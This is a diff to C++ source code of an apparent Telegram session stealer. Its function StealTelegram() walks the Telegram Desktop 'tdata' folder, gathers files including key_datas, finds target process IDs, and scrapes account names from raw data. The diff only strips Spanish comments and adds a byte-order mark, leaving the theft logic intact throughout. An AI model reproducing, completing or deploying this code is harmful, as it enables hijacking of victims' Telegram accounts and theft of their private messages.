@@ -1,4 +1,4 @@
-#include "tgsteal.h"
+﻿#include "tgsteal.h"
 #include "fhandle.h"
 #include "../utils/str.h"
 #include <windows.h>
@@ -25,7 +25,7 @@ std::string LowerS(std::string s) {
     return s;
 }
 
-// Pids extra por nombre de exe (por si TokenPids no lo caza)
+
 void PidsByExe(const wchar_t* exe, std::vector<DWORD>& out) {
     std::wstring want = exe;
     for (auto& c : want) c = (wchar_t)towlower(c);
@@ -84,7 +84,7 @@ bool Blocked(const std::string& relLow) {
     for (auto b : blk) {
         if (relLow.find(b) != std::string::npos) return true;
     }
-    // caches: bloquear todo lo que sea cache salvo que sea map/settings clave
+
     if (relLow.find("cache") != std::string::npos) return true;
     return false;
 }
@@ -128,7 +128,7 @@ bool IsUserCh(char c) {
 bool HasLetter(const std::string& s) {
     for (unsigned char c : s) {
         if ((c >= 'A' && c <= 'Z') || (c >= 'a' && c <= 'z') ||
-            c >= 0xC0)  // letra acentuada UTF-8
+            c >= 0xC0)
             return true;
     }
     return false;
@@ -154,11 +154,11 @@ bool GarbageName(const std::string& s) {
     return false;
 }
 
-// Extrae siguiente string legible tras un marcador (first_name, etc.)
+
 std::string NextName(const std::string& blob, size_t from) {
     size_t n = blob.size();
     size_t i = from;
-    // saltar hasta 160 bytes de basura (longitudes, \0, ":, etc.)
+
     size_t lim = (std::min)(n, from + 160);
     while (i < lim) {
         unsigned char c = (unsigned char)blob[i];
@@ -177,12 +177,12 @@ std::string NextName(const std::string& blob, size_t from) {
         i++;
     }
     std::string o = TrimS(blob.substr(s, i - s));
-    // cortar colas típicas ("username...", datos pegados)
+
     if (o.size() > 64) o.resize(64);
     o = TrimS(o);
     if (o.size() < 2 || o.size() > 32) return {};
     if (GarbageName(o)) return {};
-    // debe parecer nombre: al menos 2 letras
+
     int letters = 0;
     for (unsigned char c : o) {
         if ((c >= 'A' && c <= 'Z') || (c >= 'a' && c <= 'z') || c >= 0xC0)
@@ -192,7 +192,7 @@ std::string NextName(const std::string& blob, size_t from) {
     return o;
 }
 
-}  // namespace
+}
 
 TgOut StealTelegram() {
     TgOut o;
@@ -243,7 +243,7 @@ TgOut StealTelegram() {
                                       ? full.substr(base.size() + 1)
                                       : e.path().filename().string();
                 std::string relLow = LowerS(rel);
-                // normalizar separador
+
                 for (auto& c : relLow) {
                     if (c == '/') c = '\\';
                 }
@@ -257,7 +257,7 @@ TgOut StealTelegram() {
             }
         }
     }
-    // key_datas en raiz de tdata por si el walk lo salto
+
     {
         std::string kd = tdata + "\\key_datas";
         bool have = false;
